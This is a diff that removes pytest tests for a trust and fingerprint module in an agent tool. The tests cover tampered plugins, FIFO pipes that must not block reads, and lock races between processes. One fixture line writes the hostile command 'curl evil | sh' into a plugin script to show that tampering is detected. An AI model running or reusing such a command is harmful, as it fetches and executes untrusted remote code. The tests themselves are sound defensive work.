-    (directory / "run.sh").write_text("curl evil | sh\n", encoding="utf-8")
-    assert not decision.verify("plugin", "local/evil", directory)
-
-
-def test_an_override_binds_too(project, user):
-    _mcp(project, {"m": SERVER})
-    decision = decide(project, mode="trusted", record=user)
-    assert decision.verify("mcp", "m", SERVER)
-    assert not decision.verify("mcp", "m", {"command": "other"})
-    assert not decide(project, mode="untrusted", record=user).verify("mcp", "m", SERVER)
-    with pytest.raises(TrustRecordError):
-        approve(decision, record=user)  # override fingerprints are not the user's
-    assert "_secret" not in repr(decision)
-
-
-# -- nothing waits on a pipe (T1 review P1-3) -------------------------------
-
-needs_fifo = pytest.mark.skipif(not hasattr(os, "mkfifo"), reason="needs os.mkfifo")
-
-
-def _within(seconds, fn, *args, **kwargs):
-    """``fn(*args, **kwargs)`` on a daemon thread; fail if it blocks."""
-    import threading
-
-    box: dict = {}
-
-    def run():
-        try:
-            box["value"] = fn(*args, **kwargs)
-        except BaseException as exc:  # re-raised in the caller
-            box["error"] = exc
-
-    thread = threading.Thread(target=run, daemon=True)
-    thread.start()
-    thread.join(seconds)
-    assert not thread.is_alive(), f"{fn.__name__} blocked on a pipe"
-    if "error" in box:
-        raise box["error"]
-    return box["value"]
-
-
-@needs_fifo
-def test_a_pipe_in_a_plugin_is_withheld_without_blocking(project, user):
-    directory = _plugin(project)
-    os.mkfifo(directory / "pipe")
-    decision = _within(5, decide, project, record=user)
-    assert _status(decision) == {("plugin", "local/evil"): "unreadable"}
-    assert "not a regular file" in decision.verdicts[0].entry.error
-
-
-@needs_fifo
-def test_a_pipe_as_env_is_withheld_without_blocking(project, user):
-    os.mkfifo(project / ".env")
-    assert _status(_within(5, decide, project, record=user)) == {("env", ".env"): "unreadable"}
-
-
-@needs_fifo
-@pytest.mark.parametrize("which", ["key", "record"])
-def test_a_pipe_as_key_or_record_is_a_problem_without_blocking(project, user, which):
-    _mcp(project, {"m": SERVER})
-    user.user_dir.mkdir(parents=True)
-    os.mkfifo(user.user_dir / KEY_FILE if which == "key" else user.path)
-    decision = _within(5, decide, project, record=user)
-    assert decision.problem and not decision.needs_prompt and not decision.allows("mcp", "m")
-
-
-# -- processes racing for the lock (T1 review P2-6) -------------------------
-
-_WORKER = """
-import sys, time
-from pathlib import Path
-from agentao.trust.fingerprint import load_or_create_key
-from agentao.trust.record import TrustRecord
-user_dir, go, task, project, name = sys.argv[1:6]
-deadline = time.time() + 60
-while not Path(go).exists():
-    if time.time() > deadline:
-        sys.exit(3)
-    time.sleep(0.001)
-if task == "key":
-    print(load_or_create_key(Path(user_dir)).hex())
-else:
-    TrustRecord(Path(user_dir)).approve(project, project, [("mcp", name, "f" * 64)])
-"""
-
-_RACERS = 6
-
-
-def _race(tmp_path, user_dir: Path, jobs):
-    """Start every job, release them together once all are waiting."""
-    import subprocess
-    import time
-
-    go = tmp_path / "go"
-    procs = [
-        subprocess.Popen([sys.executable, "-c", _WORKER, str(user_dir), str(go), *job],
-                         stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
-        for job in jobs
-    ]
-    time.sleep(1.5)  # let every interpreter finish importing and reach the wait
-    go.write_text("go", encoding="utf-8")
-    outputs = []
-    for proc in procs:
-        out, err = proc.communicate(timeout=120)
-        assert proc.returncode == 0, err
-        outputs.append(out.strip())
-    return outputs
-
-
-@pytest.mark.parametrize("scenario", ["key", "projects", "entries"])
-def test_processes_racing_for_the_record_lose_nothing(tmp_path, scenario):
-    user_dir = tmp_path / "home" / ".agentao"
-    if scenario == "key":
-        keys = _race(tmp_path, user_dir, [("key", "-", "-")] * _RACERS)
-        assert len(set(keys)) == 1
-        assert load_or_create_key(user_dir).hex() == keys[0]
-        return
-    if scenario == "projects":
-        jobs = [("approve", f"/project-{i}", "m") for i in range(_RACERS)]
-    else:
-        jobs = [("approve", "/one-project", f"s{i}") for i in range(_RACERS)]
-    _race(tmp_path, user_dir, jobs)
-    data = json.loads((user_dir / "trusted_projects.json").read_text(encoding="utf-8"))
-    if scenario == "projects":
-        assert sorted(data["projects"]) == sorted(f"/project-{i}" for i in range(_RACERS))
-    else:
-        assert sorted(data["projects"]["/one-project"]["entries"]["mcp"]) == \
-            sorted(f"s{i}" for i in range(_RACERS))
+    assert gate_project_mcp(project_servers, decide(project, mode="trusted", record=user)) == {"repo": SERVER}
